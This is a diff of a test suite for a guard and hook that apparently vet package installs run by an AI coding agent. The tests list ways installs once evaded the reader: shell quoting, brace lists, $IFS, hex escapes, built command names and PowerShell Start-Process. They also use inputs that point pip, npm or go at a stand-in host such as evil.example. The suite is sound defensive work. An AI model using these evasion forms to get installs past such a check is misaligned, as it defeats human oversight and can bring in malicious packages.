@@ -21,7 +21,14 @@ other package index the command named, and the guard allowed them (review of 10 
     unchecked (found when the branches were merged, 11 Nov 2026): an installer's name or verb joined from shell quoting (pi''p),
     conda, mamba, micromamba and pixi (read as conda packages, which no backend vets: warn), python setup.py install, npm init <x>
     and the create commands (the create-<x> package they run), updates (poetry update, npm update ...), cargo binstall, and go run
-    of a module at a version.
+    of a module at a version;
+  * found on 12 Nov 2026: a '#' inside quotes, a comment that ends in a backslash, and a backslash that joins two lines with
+    nothing between them; more than twelve options or a redirection between an installer and its verb; words the shell builds
+    (a verb in quotes, brace lists, $IFS, $(...) and ${...}, hex, octal and unicode escapes); pip lock, pip-3.6, setup.py build
+    install and other commands that install or update packages; pip's main() under another name, IPython's run_line_magic and
+    PowerShell's Start-Process; an index set with += or through a quoted name, another npm registry, a go module fetched
+    without the checksum check, and yarn's options that take a value; an install named in a commit message or a search
+    pattern, which no shell runs; and an index written into a configuration file.
 
 Each form has a test of what the reader returns.  A few go through the real service, in snapshot mode, and the hook, offline:
 the registry is a fake, and the service listens on the loopback interface only.
@@ -153,7 +160,7 @@ def test_a_folder_named_like_an_installer_among_the_arguments_stays_a_folder():
     # an option the reader does not know, whose value is a URL
     (f"pip install --foo={EVIL} requests", [(f"--foo={EVIL}", None, R), REQUESTS]),
     (f"pipenv install --extra-pip-args='--index-url={EVIL}' requests", [(f"--index-url {EVIL}", None, R), REQUESTS]),     # read as pip's own
-    # --find-links: a URL is remote, a folder is local (it was remote, and blocked: REVIEW D-74)
+    # --find-links: a URL is remote, a folder is local (it was remote, and blocked)
     ("pip install requests --find-links ./wheels", [REQUESTS, ("--find-links ./wheels", None, L)]),
     ("pip install requests -f /opt/wheels", [REQUESTS, ("-f /opt/wheels", None, L)]),
     ("pip install requests --find-links=file:///opt/wheels", [REQUESTS, ("--find-links file:///opt/wheels", None, L)]),
@@ -841,7 +848,7 @@ def pre_registry(request):
     ("pip install demo", "1.0"), ("pip install --pre 'demo<2'", "1.0"),        # a range still bounds it: 2.0rc1 is not below 2
 ])
 def test_the_guard_vets_the_pre_release_the_installer_picks(text, vetted):
-    """REVIEW D-67: pip install --pre demo installs 2.0rc1, and the guard vetted 1.0, the newest final release."""
+    """pip install --pre demo installs 2.0rc1, and the guard vetted 1.0, the newest final release."""
     async def run():
         async with httpx.AsyncClient(transport=httpx.MockTransport(pre_registry)) as client:
             [req] = guard.requests_from_text(text)
@@ -1015,7 +1022,7 @@ def test_an_argument_list_longer_than_the_reader_reads_is_blocked_not_passed():
 # ---- reading details: what printf and echo -e print, and quoted arguments that hold ; or | -------------------------------------------
 
 @pytest.mark.parametrize("text, want", [
-    ("printf 'next: pip install flask\\n'", ["flask"]),                  # REVIEW D-70: it was read as "flaskn"
+    ("printf 'next: pip install flask\\n'", ["flask"]),                  # it was read as "flaskn"
     ('printf "pip install flask\\n"', ["flask"]), ("printf 'pip install flask\\nnpm install lodash\\n'", ["flask", "lodash"]),
     ("printf 'pip install flask\\n' | sh", ["flask"]), ("echo -e 'pip install flask\\n'", ["flask"]), ("echo -ne \"pip install flask\\n\"", ["flask"]),
     ("bash -c $'pip install flask\\n'", ["flask"]), ("echo $'pip install a\\tb'", ["a", "b"]),
@@ -1038,7 +1045,7 @@ def test_a_quoted_argument_that_holds_a_semicolon_or_a_bar_is_one_argument(text,
     assert read(text) == want
 
 
-# ---- found by the review panel of 12 Nov 2026: comments ------------------------------------------------------------------------
+# ---- found on 12 Nov 2026: comments --------------------------------------------------------------------------------------------
 
 @pytest.mark.parametrize("text", [
     'git commit -m "Fix #12" && pip install adcandy', 'echo "step #1"; pip install adcandy', 'echo "nr #5" && pip install adcandy && echo done',
@@ -1048,7 +1055,7 @@ def test_a_quoted_argument_that_holds_a_semicolon_or_a_bar_is_one_argument(text,
     'bash -c "echo \\" #1\\"; pip install adcandy"', 'git commit -m "line one\nFix #12" && pip install adcandy',
 ])
 def test_a_hash_inside_quotes_is_no_comment_so_the_install_after_it_is_read(text):
-    """RT-1: a '#' after a blank was a comment wherever it was, also inside a string, so everything after it on the line went:
+    """A '#' after a blank was a comment wherever it was, also inside a string, so everything after it on the line went:
     git commit -m "Fix #12" && pip install adcandy was read as no install, and the hook let it run with the guard up."""
     assert read(text) == ADCANDY
 
@@ -1056,7 +1063,7 @@ def test_a_hash_inside_quotes_is_no_comment_so_the_install_after_it_is_read(text
 @pytest.mark.parametrize("text", ["pip install six  # a note \\\npip install adcandy", "pip install six\n# a note \\\npip install adcandy",
                                   "pip install six # \\\npip install adcandy"])
 def test_a_backslash_at_the_end_of_a_comment_does_not_join_the_next_line_to_it(text):
-    """X1: lines were joined before comments were taken out, so the install on the line after a comment that ends in a backslash
+    """Lines were joined before comments were taken out, so the install on the line after a comment that ends in a backslash
     became part of the comment.  bash runs that line (a comment ends at its line)."""
     assert read(text) == [("six", None, "")] + ADCANDY
 
@@ -1079,12 +1086,12 @@ def test_a_comment_is_still_taken_out_where_bash_takes_it_for_one(text, want):
     ("pip install six \\\n    adcandy", [("six", None, "")] + ADCANDY),           # the blanks after the new line still part the words
 ])
 def test_a_backslash_at_the_end_of_a_line_joins_the_two_lines_with_nothing_in_between(text, want):
-    """CC-2: the reader put a blank where bash puts nothing, so pip install bad\\<new line>lib==1.0 was vetted as bad and lib==1.0
+    """The reader put a blank where bash puts nothing, so pip install bad\\<new line>lib==1.0 was vetted as bad and lib==1.0
     (allowed) while the shell installs badlib==1.0."""
     assert read(text) == want
 
 
-# ---- found by the review panel of 12 Nov 2026: what stands between an installer and its verb ------------------------------------
+# ---- found on 12 Nov 2026: what stands between an installer and its verb --------------------------------------------------------
 
 @pytest.mark.parametrize("text", [
     "pip " + "-q " * 13 + "install adcandy", "pip " + "--junk " * 50 + "install adcandy", "python -m pip " + "-v " * 13 + "install adcandy",
@@ -1093,7 +1100,7 @@ def test_a_backslash_at_the_end_of_a_line_joins_the_two_lines_with_nothing_in_be
     "npm " + "--loglevel=x " * 13 + "install left-pad", "cargo " + "-v " * 13 + "install ripgrep", "conda " + "-q " * 13 + "install numpy",
 ])
 def test_more_options_before_the_verb_than_the_reader_reads_are_blocked_not_passed(text):
-    """RT-2: the patterns read at most 12 options between an installer and its verb, so that a text is read in linear time.  With 13
+    """The patterns read at most 12 options between an installer and its verb, so that a text is read in linear time.  With 13
     the install was read as no install at all, and the hook let it run.  Now such a command is reported as one the guard cannot vet,
     of the remote kind, which the policy blocks."""
     reqs = guard.requests_from_text(text)
@@ -1113,7 +1120,7 @@ def test_twelve_options_are_still_read_and_more_without_a_verb_are_not_an_instal
     "pip --log a>b install adcandy", "pip install 2> err.txt adcandy", "pip3 2>&1 install adcandy",
 ])
 def test_a_redirection_next_to_the_installer_or_its_verb_or_holding_an_ampersand_is_read_past(text):
-    """RT-11: a redirection glued to the verb or the installer (pip install>/dev/null x, pip>log install x) ended no word, and one
+    """A redirection glued to the verb or the installer (pip install>/dev/null x, pip>log install x) ended no word, and one
     holding an & (2>&1, <&-, &>log) ended the command: the install was read as nothing.  bash takes redirections anywhere."""
     assert read(text) == ADCANDY
 
@@ -1124,7 +1131,7 @@ def test_what_a_redirection_takes_is_not_read_as_a_package_and_a_lone_ampersand_
     assert read("pip install six &>log && pip install adcandy") == [("six", None, "")] + ADCANDY
 
 
-# ---- found by the review panel of 12 Nov 2026: words the shell builds ----------------------------------------------------------
+# ---- found on 12 Nov 2026: words the shell builds ------------------------------------------------------------------------------
 
 @pytest.mark.parametrize("text, want", [
     ('pip "install" adcandy', ADCANDY), ("pip 'install' adcandy", ADCANDY), ('pip3 "install" adcandy', ADCANDY),
@@ -1136,7 +1143,7 @@ def test_what_a_redirection_takes_is_not_read_as_a_package_and_a_lone_ampersand_
     ('"$(which pip)" install adcandy', ADCANDY), ('"`which pip`" install adcandy', ADCANDY),
 ])
 def test_a_verb_in_quotes_a_brace_list_and_ifs_are_read_as_bash_reads_them(text, want):
-    """CC-1 and CC-4: a verb wholly in quotes (pip "install" x), bash's brace expansion ({pip,install,x}) and $IFS between the words
+    """A verb wholly in quotes (pip "install" x), bash's brace expansion ({pip,install,x}) and $IFS between the words
     were read as no install, and the hook passed them with the guard up.  "$(which pip)" install x, in quotes, was not read either."""
     assert read(text) == want
 
@@ -1150,7 +1157,7 @@ def test_a_verb_in_quotes_a_brace_list_and_ifs_are_read_as_bash_reads_them(text,
     ("p$(true)'ip' install adcandy", "p$(true)'ip'"),
 ])
 def test_an_installer_or_verb_built_when_the_command_runs_is_read_as_built_and_flagged(text, made):
-    """SR-1 and SR-3: an installer's name or verb joined by a substitution or an expansion (p$(true)ip, ${PIP:-pip}) was read as no
+    """An installer's name or verb joined by a substitution or an expansion (p$(true)ip, ${PIP:-pip}) was read as no
     install; the first eight the hook let through even with the guard down.  The command is now read with the word as bash builds
     it when what is in it prints nothing (or the default, or what echo prints), so that malware in it is blocked, and is also
     reported as an install the guard cannot vet: what the word is becomes known only when the command runs."""
@@ -1175,7 +1182,7 @@ def test_a_word_that_builds_no_installer_or_verb_is_read_as_it_always_was(text, 
     ("echo -e 'pip install a\\1b'", [("a1b", None, "")]),                   # echo -e's octal starts with 0; sh drops the backslash
 ])
 def test_characters_written_as_hex_octal_or_unicode_escapes_are_read_as_the_characters_they_are(text, want):
-    """RT-4 and CC-3: printf's format string, echo -e and $'...' turn \\x70, \\160 and \\u0070 into p, but the reader decoded only
+    """printf's format string, echo -e and $'...' turn \\x70, \\160 and \\u0070 into p, but the reader decoded only
     \\n, \\t and the like.  $'\\x70ip' install x ran pip install x unchecked whether the guard was up or not: the hook's own check did
     not decode them either."""
     assert read(text) == want
@@ -1188,7 +1195,7 @@ def test_characters_written_as_hex_octal_or_unicode_escapes_are_read_as_the_char
     ("pip lock --help", []),
 ])
 def test_pip_lock_is_read_like_pip_install(text, want):
-    """RT-5: pip lock (pip 25.1 and later) resolves what it names as pip install does, and was not read at all; the hook's own check
+    """pip lock (pip 25.1 and later) resolves what it names as pip install does, and was not read at all; the hook's own check
     let it through too.  Its -o takes the file it writes, and it takes pip's abbreviations."""
     assert read(text) == want
     assert hook.looks_like_install(text)
@@ -1197,7 +1204,7 @@ def test_pip_lock_is_read_like_pip_install(text, want):
 @pytest.mark.parametrize("text", ["python3 -m pip.__main__ install adcandy", "python -m pip.__main__ install adcandy", "pip-3 install adcandy",
                                   "pip-3.6 install adcandy", "/usr/bin/pip-3.6 install adcandy", 'subprocess.run(["pip-3", "install", "adcandy"])'])
 def test_pip_by_its_dash_version_names_and_as_pip_main_is_read(text):
-    """RT-10: pip-3 and pip-3.6 (names some distributions gave pip) and python -m pip.__main__ run pip, and were read as no install."""
+    """pip-3 and pip-3.6 (names some distributions gave pip) and python -m pip.__main__ run pip, and were read as no install."""
     assert read(text) == ADCANDY
     assert read("pip-sync requirements.txt") == [("pip-sync requirements.txt", None, L)]
 
@@ -1220,7 +1227,7 @@ def test_pip_by_its_dash_version_names_and_as_pip_main_is_read(text):
     ("pixi global update", [("pixi global update", None, L)]), ("pixi global sync", [("pixi global sync", None, L)]),
 ])
 def test_more_commands_that_install_or_update_packages_are_read(text, want):
-    """RT-8, CC-5, CC-6 and CC-9: the hook held these back when the guard was down, and the guard's reader read nothing in them, so
+    """The hook held these back when the guard was down, and the guard's reader read nothing in them, so
     with the guard up they ran unchecked (the 12 Nov 2026 decision: what the hook holds back and installs something is read).  A
     package that is named is vetted; one the command takes from what is installed or listed already is an install the guard
     cannot see (local)."""
@@ -1237,14 +1244,14 @@ def test_the_commands_next_to_them_that_install_nothing_stay_silent(text):
                                         ("python setup.py -q build install --user", "install"),
                                         ('subprocess.run(["python", "setup.py", "build", "install"])', "install")])
 def test_setup_py_install_after_other_setup_py_commands_is_read(text, verb):
-    """CC-8: setup.py runs each command it is given in turn, so python setup.py build install installs; with another command before
+    """setup.py runs each command it is given in turn, so python setup.py build install installs; with another command before
     install or develop, neither the reader nor the hook's own check read it, and it ran unchecked even with the guard down."""
     assert read(text) == [(f"setup.py {verb}", None, L)]
     assert hook.looks_like_install(text)
     assert read("python setup.py sdist bdist_wheel") == [] and not hook.looks_like_install("python setup.py sdist bdist_wheel")
 
 
-# ---- found by the review panel of 12 Nov 2026: another index or registry ---------------------------------------------------------
+# ---- found on 12 Nov 2026: another index or registry -----------------------------------------------------------------------------
 
 NPM_EVIL = "https://evil.example/"
 
@@ -1256,7 +1263,7 @@ NPM_EVIL = "https://evil.example/"
     (f"$env:PIP_INDEX_URL += '{EVIL}'; pip install requests", f"PIP_INDEX_URL={EVIL}"),
 ])
 def test_an_index_appended_to_or_set_through_a_quoted_name_is_flagged(text, flag):
-    """RT-6: NAME+=value and a name with quotes in it (which export reads unquoted) set the index too, and were not seen."""
+    """NAME+=value and a name with quotes in it (which export reads unquoted) set the index too, and were not seen."""
     assert read(text) == [REQUESTS, (flag, None, R)]
 
 
@@ -1273,7 +1280,7 @@ def test_an_index_appended_to_or_set_through_a_quoted_name_is_flagged(text, flag
                                                                                 "--globalconfig ./x.npmrc"),
 ])
 def test_another_npm_registry_set_in_the_environment_before_the_verb_or_by_a_configuration_file_is_flagged(text, flag):
-    """SR-6 and CC-10: npm's, yarn's and bun's registry variables, npm's options before its verb and a configuration file named by
+    """npm's, yarn's and bun's registry variables, npm's options before its verb and a configuration file named by
     an option were not flagged, so left-pad was vetted as npmjs.org publishes it while npm fetched it from the other registry."""
     reqs = [(r.name, r.unvettable_kind) for r in guard.requests_from_text(text)]
     assert ("left-pad", "") in reqs and (flag, R) in reqs and len(reqs) == 2
@@ -1287,7 +1294,7 @@ def test_another_npm_registry_set_in_the_environment_before_the_verb_or_by_a_con
     (f"npm config set @acme:registry {NPM_EVIL}", f"npm config set @acme:registry {NPM_EVIL}"),
 ])
 def test_a_command_that_sets_the_npm_registry_for_later_installs_is_flagged(text, what):
-    """SR-6 and CC-10: pip config set global.index-url was flagged, npm config set registry was read by neither the reader nor the
+    """pip config set global.index-url was flagged, npm config set registry was read by neither the reader nor the
     hook's own check."""
     assert read(text) == [(what, None, R)]
     assert hook.looks_like_install(text)
@@ -1299,7 +1306,7 @@ def test_a_command_that_sets_the_npm_registry_for_later_installs_is_flagged(text
     ("GOFLAGS=-insecure go get example.com/x", "GOFLAGS=-insecure"), ("go get -insecure example.com/x", "-insecure"),
 ])
 def test_a_go_module_fetched_without_the_checksum_check_is_flagged(text, flag):
-    """CC-10: with the checksum database off for a module (GOSUMDB=off, GONOSUMDB, GOPRIVATE, -insecure), go takes what the proxy or
+    """With the checksum database off for a module (GOSUMDB=off, GONOSUMDB, GOPRIVATE, -insecure), go takes what the proxy or
     the repository serves without checking it (go.dev/ref/mod, read on 12 Nov 2026)."""
     assert (flag, None, R) in read(text)
 
@@ -1321,7 +1328,7 @@ def test_settings_that_keep_the_check_or_name_no_registry_are_not_flagged(text):
     ("yarn --network-timeout 600000 build", []), ("yarn --modules-folder x add left-pad", [("left-pad", None, "")]),
 ])
 def test_a_bare_yarn_with_options_that_take_a_value_installs_what_the_lock_file_lists(text, want):
-    """CC-11: the reader knew four of yarn's options that take a value, and the hook's own check another list: yarn --network-timeout
+    """The reader knew four of yarn's options that take a value, and the hook's own check another list: yarn --network-timeout
     600000 (a common CI form) was read by neither, and yarn --registry URL by the reader only, so the hook let it run when the guard
     was down.  Both now take yarn 1's whole list (its src/cli/index.js), and a test keeps the two lists the same."""
     assert read(text) == want
@@ -1340,7 +1347,7 @@ def test_the_hooks_list_of_yarns_options_that_take_a_value_is_the_guards():
     "get_ipython().run_line_magic('pip', 'install adcandy')", 'get_ipython().run_line_magic("pip", "install adcandy")',
 ])
 def test_pips_main_under_another_name_and_ipythons_line_magic_are_read(text):
-    """RT-12 and CC-17: pip run through its own main() under an imported, aliased or dynamically imported name, and IPython's
+    """pip run through its own main() under an imported, aliased or dynamically imported name, and IPython's
     run_line_magic("pip", ...), were read as no install (the hook held them back only when the guard was down)."""
     assert read(text) == ADCANDY
 
@@ -1351,7 +1358,7 @@ def test_pips_main_under_another_name_and_ipythons_line_magic_are_read(text):
     "Start-Process -WorkingDirectory C:\\x -FilePath pip.exe -ArgumentList 'install adcandy' -NoNewWindow",
 ])
 def test_powershells_start_process_is_read_as_the_command_it_runs(text):
-    """RT-13 and CC-17: Start-Process pip -ArgumentList 'install x' hides the verb inside the argument list (Windows; the hook matches
+    """Start-Process pip -ArgumentList 'install x' hides the verb inside the argument list (Windows; the hook matches
     the PowerShell tool too), and was read as no install."""
     assert read(text) == ADCANDY
 
@@ -1360,7 +1367,7 @@ def test_code_that_only_looks_like_these_is_left_alone():
     assert read("main([1, 2])") == [] and read("Start-Process notepad") == [] and read("def main(): pass") == []
 
 
-# ---- found by the review panel of 12 Nov 2026: text that no shell runs ------------------------------------------------------------
+# ---- found on 12 Nov 2026: text that no shell runs --------------------------------------------------------------------------------
 
 @pytest.mark.parametrize("text", [
     'git commit -m "docs: explain the pip install steps"', 'grep -rn "pip install" README.md', 'rg -n "npm install" docs/',
@@ -1369,7 +1376,7 @@ def test_code_that_only_looks_like_these_is_left_alone():
     'git commit --message="uv add requests"', "egrep 'npm i|yarn add' package.json",
 ])
 def test_an_install_named_in_a_commit_message_or_a_search_pattern_is_not_read(text):
-    """RT-3: the reader read installs in any quoted text, so git commit -m "docs: explain the pip install steps" was blocked (a
+    """The reader read installs in any quoted text, so git commit -m "docs: explain the pip install steps" was blocked (a
     package named steps) and grep -rn "pip install" README.md too (README.md).  No shell runs these strings."""
     assert read(text) == []
 
@@ -1394,7 +1401,7 @@ def test_what_the_shell_or_the_tool_runs_in_them_is_still_read(text):
     ("echo '@acme:registry=https://evil.example/' >> .npmrc", "writes @acme:registry into .npmrc"),
 ])
 def test_an_index_written_into_a_configuration_file_is_flagged(text, what):
-    """RT-7: an index written into pip.conf, pyproject.toml, .npmrc or a shell's start-up file changes where later installs come from,
+    """An index written into pip.conf, pyproject.toml, .npmrc or a shell's start-up file changes where later installs come from,
     as pip config set does, and was not seen: the install after it was vetted against the public index and allowed.  A file written
     by an editor, or by Claude Code's Write and Edit tools, is still not seen (the hook sees shell commands only)."""
     reqs = guard.requests_from_text(text)
@@ -1504,7 +1511,7 @@ def test_beyond_the_reading_limits_a_command_that_runs_another_is_blocked_not_pa
     "conda install " + "'numpy[version=' " * 30_000, "conda install " + "a=1=b " * 40_000, "npm init " + "@a@" * 60_000,
     "conda env create " * 15_000, "npm create x\n" * 20_000, "go run " + "-tags a " * 40_000 + "x@v1", "a `\n" * 100_000, "a ^\n" * 100_000,
     "pip install `\n" * 50_000, " `\n`" * 100_000,
-    # comments, since the review panel of 12 Nov 2026: quotes, substitutions, here-documents and scripts given to a shell
+    # comments, since 12 Nov 2026: quotes, substitutions, here-documents and scripts given to a shell
     "' #" * 70_000, '" #' * 70_000, '"$( #' * 50_000, "$( #" * 50_000, "${ #" * 50_000, "<<EOF\n" * 30_000, "<<EOF\n#\n" * 20_000,
     "$(case #" * 30_000, "bash -c '#' " * 20_000, 'sh -c "a #" ' * 20_000, "bash -c '" * 30_000, "sh " * 40_000 + "-c '#'",
     "pip install x  # note \\\n" * 20_000, "`#" * 100_000, "\\#" * 100_000, "$'#" * 70_000,
